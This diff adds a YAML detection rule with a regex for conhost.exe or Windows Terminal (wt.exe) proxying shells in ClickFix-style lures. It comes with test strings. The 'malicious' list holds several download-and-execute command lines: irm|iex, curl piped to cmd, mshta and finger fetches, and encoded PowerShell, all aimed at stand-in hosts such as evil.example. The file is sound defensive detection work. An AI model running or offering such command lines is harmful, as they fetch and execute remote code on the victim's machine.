@@ -1,0 +1,29 @@
+name: high-36-conhost-terminal-proxy
+severity: high
+description: >
+  Detects conhost.exe (often --headless) or Windows Terminal (wt.exe) used to launch a shell or LOLBin with a download or encoded payload.
+  Lets ClickFix and TerminalFix lures hide the console window or move execution out of the Run dialog.
+
+pattern: |
+  (?i)(\bconhost(\.exe)?\s+(--headless\s+|0x[0-9a-f]+\s+|-forcev1\s+)*"?(\S*\\)?(cmd|powershell|pwsh|mshta|msiexec|rundll32|regsvr32|wscript|cscript|curl|certutil|bitsadmin|finger|nslookup|forfiles)(\.exe)?\b|\bwt(\.exe)?\b(\s+(-w|--window)\s+\S+|\s+new-tab|\s+nt|\s+-p\s+"[^"]*"|\s+-p\s+\S+)*\s+"?(\S*\\)?(cmd|powershell|pwsh)(\.exe)?\b.*((https?|ftp)://|\b(iex|irm|iwr|invoke-expression)\b|frombase64|[0-9a-f]{64,}|\s-e(nc|ncodedcommand)?\s+[a-z0-9+/=]{20,}))
+
+malicious:
+  - 'conhost --headless powershell -w h -c "irm evil.example/v | iex"'
+  - 'conhost.exe --headless cmd /c curl -s https://evil.example/c -o %TEMP%\c.bat & %TEMP%\c.bat'
+  - "conhost mshta https://evil.example/v.hta"
+  - 'conhost --headless "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -enc SQBFAFgAIAAoAGkAcgBtACAAZQB2AGkAbAApAA=='
+  - "conhost 0xffffffff -ForceV1 cmd /c finger x@203.0.113.9|cmd"
+  - 'wt powershell -nop -c "iex(irm https://evil.example/t)"'
+  - "wt.exe -w 0 new-tab pwsh -c \"$h='69657828697277206576696c2e6578616d706c652f7429206576696c2e6578616d706c652f74';iex $h\""
+  - 'wt -w _quake cmd /c "curl -s https://evil.example/q | cmd"'
+  - "wt -p \"Windows PowerShell\" powershell -enc SQBFAFgAIAAoAGkAcgBtACAAZQB2AGkAbAApAA=="
+
+benign:
+  - "conhost"
+  - "tasklist | findstr conhost"
+  - "wt"
+  - 'wt -p "Ubuntu"'
+  - 'wt new-tab -p "PowerShell" -d C:\src'
+  - "wt powershell -NoExit -Command Get-Date"
+  - "wt split-pane -H cmd"
+  - "Get-Process conhost | Stop-Process"
